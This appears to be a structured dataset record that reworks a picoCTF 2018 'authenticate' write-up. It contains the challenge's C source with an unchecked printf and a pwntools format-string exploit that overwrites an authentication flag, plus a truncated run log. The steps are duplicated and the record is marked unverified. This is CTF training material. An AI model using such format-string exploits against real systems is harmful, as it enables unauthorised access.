@@ -1,0 +1,164 @@
+{
+  "id": "dvd848-ctfs-ffa9a3e3201f",
+  "technique_id": "TECH-46F328BC57F3EA42",
+  "name": "authenticate",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "format_string",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Can you authenticate to this service and get the flag?",
+  "concept": "Can you authenticate to this service and get the flag?",
+  "objective": "Reproduce the documented solution for authenticate and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/authenticate.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_picoCTF/authenticate.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:29.732883+00:00",
+    "content_sha256": "baff66eb2eddf77f3d3907a4b78994ea376c618019ffdf50a5e235909846358c",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "9e48cd3776e5b9238d786f1f47ebb98167dac5865ac51b9f5d096bfabfa08602",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: Missing parentheses in call to 'print'. Did you mean print(...)? (<step-2>, line 32)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/authenticate.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/authenticate.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:29.732910+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "authenticate",
+      "format_string",
+      "picoCTF"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you authenticate to this service and get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\nint authenticated = 0;\n\nint flag() {\n  char flag[48];\n  FILE *file;\n  file = fopen(\"flag.txt\", \"r\");\n  if (file == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(flag, sizeof(flag), file);\n  printf(\"%s\", flag);\n  return 0;\n}\n\nvoid read_flag() {\n  if (!authenticated) {\n    printf(\"Sorry, you are not *authenticated*!\\n\");\n  }\n  else {\n    printf(\"Access Granted.\\n\");\n    flag();\n  }\n\n}\n\nint main(int argc, char **argv) {\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n\n  char buf[64];\n  \n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  \n  printf(\"Would you like to read the flag? (yes/no)\\n\");\n\n  fgets(buf, sizeof(buf), stdin);\n  \n  if (strstr(buf, \"no\") != NULL) {\n    printf(\"Okay, Exiting...\\n\");\n    exit(1);\n  }\n  else if (strstr(buf, \"yes\") == NULL) {\n    puts(\"Received Unknown Input:\\n\");\n    printf(buf);\n  }\n  \n  read_flag();\n\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program asks us if we want to read the flag. If so, it will only print the flag if we are authenticated. Authentication is controlled by a global variable (authenticated), which we will need to modify in order to get the flag. We will do this using a format string attack, since if the input is not \"yes\" or \"no\", the program will use \"printf\" directly on it. The script: The output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nLOCAL_PATH = \"./auth\"\nREMOTE_PATH = [\"2018shell3.picoctf.com\", 26336]\n\ndef get_process(is_remote = False):\n    if is_remote:\n        return remote(*REMOTE_PATH)\n    else:\n        return process(LOCAL_PATH)\n\ndef exec_fmt(payload, is_remote = False):\n    proc = get_process(is_remote)\n    proc.sendlineafter(\"(yes/no)\", payload)\n    return proc.recvall()\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-r\", \"--is_remote\", help=\"Connect to remote server?\", action=\"store_true\")\nargs = parser.parse_args()\n\ne = ELF(LOCAL_PATH)\nlog.info(\"Address of 'authenticated': {}\".format(hex(e.symbols['authenticated'])))\n\nautofmt = FmtStr(exec_fmt)\n\nwrites = {e.symbols['authenticated']:   1}\npayload = fmtstr_payload(autofmt.offset, writes)\nlog.info(\"Payload: {}\".format(enhex(payload)))\n\nprint exec_fmt(payload, args.is_remote)",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/authenticate# python exploit.py -r\n[*] '/media/sf_CTFs/pico/authenticate/auth'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[*] Address of 'authenticated': 0x804a04c\n[+] Starting local process './auth': pid 994\n[+] Receiving all data: Done (100B)\n[*] Process './auth' stopped with exit code 0 (pid 994)\n[+] Starting local process './auth': pid 997\n[+] Receiving all data: Done (101B)\n[*] Process './auth' stopped with exit code 0 (pid 997)\n[+] Starting local process './auth': pid 1000\n[+] Receiving all data: Done (100B)\n[*] Process './auth' stopped with exit code 0 (pid 1000)\n[+] Starting local process './auth': pid 1003\n[+] Receiving all data: Done (96B)\n[*] Process './auth' stopped with exit code 0 (pid 1003)\n[+] Starting local process './auth': pid 1006\n[+] Receiving all data: Done (99B)\n[*] Process './auth' stopped with exit code 0 (pid 1006)\n[+] Starting local",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you authenticate to this service and get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\nint authenticated = 0;\n\nint flag() {\n  char flag[48];\n  FILE *file;\n  file = fopen(\"flag.txt\", \"r\");\n  if (file == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(flag, sizeof(flag), file);\n  printf(\"%s\", flag);\n  return 0;\n}\n\nvoid read_flag() {\n  if (!authenticated) {\n    printf(\"Sorry, you are not *authenticated*!\\n\");\n  }\n  else {\n    printf(\"Access Granted.\\n\");\n    flag();\n  }\n\n}\n\nint main(int argc, char **argv) {\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n\n  char buf[64];\n  \n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  \n  printf(\"Would you like to read the flag? (yes/no)\\n\");\n\n  fgets(buf, sizeof(buf), stdin);\n  \n  if (strstr(buf, \"no\") != NULL) {\n    printf(\"Okay, Exiting...\\n\");\n    exit(1);\n  }\n  else if (strstr(buf, \"yes\") == NULL) {\n    puts(\"Received Unknown Input:\\n\");\n    printf(buf);\n  }\n  \n  read_flag();\n\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program asks us if we want to read the flag. If so, it will only print the flag if we are authenticated. Authentication is controlled by a global variable (authenticated), which we will need to modify in order to get the flag. We will do this using a format string attack, since if the input is not \"yes\" or \"no\", the program will use \"printf\" directly on it. The script: The output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nLOCAL_PATH = \"./auth\"\nREMOTE_PATH = [\"2018shell3.picoctf.com\", 26336]\n\ndef get_process(is_remote = False):\n    if is_remote:\n        return remote(*REMOTE_PATH)\n    else:\n        return process(LOCAL_PATH)\n\ndef exec_fmt(payload, is_remote = False):\n    proc = get_process(is_remote)\n    proc.sendlineafter(\"(yes/no)\", payload)\n    return proc.recvall()\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-r\", \"--is_remote\", help=\"Connect to remote server?\", action=\"store_true\")\nargs = parser.parse_args()\n\ne = ELF(LOCAL_PATH)\nlog.info(\"Address of 'authenticated': {}\".format(hex(e.symbols['authenticated'])))\n\nautofmt = FmtStr(exec_fmt)\n\nwrites = {e.symbols['authenticated']:   1}\npayload = fmtstr_payload(autofmt.offset, writes)\nlog.info(\"Payload: {}\".format(enhex(payload)))\n\nprint exec_fmt(payload, args.is_remote)",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/authenticate# python exploit.py -r\n[*] '/media/sf_CTFs/pico/authenticate/auth'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[*] Address of 'authenticated': 0x804a04c\n[+] Starting local process './auth': pid 994\n[+] Receiving all data: Done (100B)\n[*] Process './auth' stopped with exit code 0 (pid 994)\n[+] Starting local process './auth': pid 997\n[+] Receiving all data: Done (101B)\n[*] Process './auth' stopped with exit code 0 (pid 997)\n[+] Starting local process './auth': pid 1000\n[+] Receiving all data: Done (100B)\n[*] Process './auth' stopped with exit code 0 (pid 1000)\n[+] Starting local process './auth': pid 1003\n[+] Receiving all data: Done (96B)\n[*] Process './auth' stopped with exit code 0 (pid 1003)\n[+] Starting local process './auth': pid 1006\n[+] Receiving all data: Done (99B)\n[*] Process './auth' stopped with exit code 0 (pid 1006)\n[+] Starting local",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:30.087421+00:00",
+  "updated_at": "2026-11-26T14:20:03.251343+00:00"
+}
